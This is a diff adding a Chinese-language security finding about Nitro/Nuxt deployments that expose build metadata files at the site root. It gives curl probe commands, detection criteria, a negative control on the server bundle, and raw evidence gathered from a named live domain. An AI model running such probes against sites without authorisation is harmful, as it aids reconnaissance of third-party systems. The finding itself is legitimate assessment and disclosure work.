@@ -1,0 +1,50 @@
+# Nitro 构建产物元数据站点根目录未授权暴露（nitro.json / package.json / package-lock.json / _headers）
+
+## 前置条件
+- 目标为 Nitro（Unjs，常见于 Nuxt 3+ / 独立 Nitro）构建产物部署；
+- 部署时把 `.output` 整目录（而非仅 `.output/public`/publicDir）发布为静态资产托管（`cloudflare-module` preset + `npx wrangler deploy` 场景典型，其他托管同样可能）；
+- 匿名可访问，无需任何认证。
+
+## 请求 / 命令
+```bash
+# ① 主判据：构建元数据
+curl -s -D - https://<TARGET>/nitro.json
+# 中 = HTTP/2 200 + content-type: application/json，正文形如（本例实测原样）：
+# {"date":"2026-11-04T23:05:58.328Z","preset":"cloudflare-module",
+#  "framework":{"name":"nitro","version":"3.0.260603-beta"},
+#  "versions":{"nitro":"3.0.260603-beta"},
+#  "serverEntry":"server/index.mjs","publicDir":"client",
+#  "commands":{"preview":"npx wrangler --cwd ./ dev","deploy":"npx wrangler --cwd ./ deploy"},
+#  "config":{"cloudflare":{"nodeCompat":true,"deployConfig":true}}}
+
+# ② 辅助面：同一根目录下其余构建文件
+curl -s https://<TARGET>/package.json         # → 200 {"private": true, "main": "./server/index.mjs"}
+curl -s https://<TARGET>/package-lock.json    # → 200 {"lockfileVersion": 1}（有依赖树时泄露面更大）
+curl -s https://<TARGET>/_headers             # → 200 "/assets/*\n  cache-control: public, max-age=31536000, immutable"
+
+# ③ 定界（必做阴性对照）：服务端入口是否可读
+curl -s -o /dev/null -w '%{http_code} %{size_download}\n' https://<TARGET>/server/index.mjs
+# 404（应用 404 页）→ 仅元数据文件泄露，影响限侦察面（本例结论）
+# 200 + MJS/JS 代码   → 升级为服务端代码泄露，需重新定级
+```
+
+## 判据
+- `/nitro.json` 返回 200 且 JSON 含 `framework.name=nitro` / `framework.version` / `preset` / `commands.deploy` 任一即成立；
+- 情报价值：框架名+精确版本（直接做版本级漏洞匹配）、部署 preset（cloudflare-module → Cloudflare Workers 部署结构）、构建时间（判断站点更新频率）、serverEntry/publicDir（部署结构推断）、wrangler 部署命令。
+
+## 失败时的常见原因
+- 站点只发布了 `.output/public`（即 publicDir）而非整个 `.output`：nitro.json / package.json 位于 public 之外，404 属正常，别在路径变体上硬试；
+- 目标不是 Nitro 构建（无 nitro.json）：可退而单测 /package.json、/package-lock.json、/_headers（_headers 可读是 Cloudflare Pages 托管特征）；
+- CDN 缓存/误报排除：加 `?v=<随机串>` 对照随机不存在的路径，确认 200 是真实文件而非 SPA 回落。
+
+## 阴性对照记录（本例）
+`/server/index.mjs` 及其 9 种路径变体均返回应用 404 页（4795B），确认服务端 bundle 未随静态资产上传、无密钥/依赖树可读，泄露范围仅限元数据文件，故定级 low、定性为侦察面 info-leak。
+
+## 原始证据
+$ curl -s -D - https://card2cash.exchange/nitro.json
+HTTP/2 200 ; content-type: application/json ; content-length: 471
+{"date":"2026-11-04T23:05:58.328Z","preset":"cloudflare-module","framework":{"name":"nitro","version":"3.0.260603-beta"},"versions":{"nitro":"3.0.260603-beta"},"serverEntry":"server/index.mjs","publicDir":"client","commands":{"preview":"npx wrangler --cwd ./ dev","deploy":"npx wrangler --cwd ./ deploy"},"config":{"cloudflare":{"nodeCompat":true,"deployConfig":true}}}
+
+$ curl -s https://card2cash.exchange/package.json → 200 53B {"private": true, "main": "./server/index.mjs"}
+$ curl -s https://card2cash.exchange/package-lock.json → 200 26B {"lockfileVersion": 1}
+$ curl -s https://card2cash.exchange/_headers → 200 62B "/assets/*\n  cache-control: public, max-age=31536000, immutable"
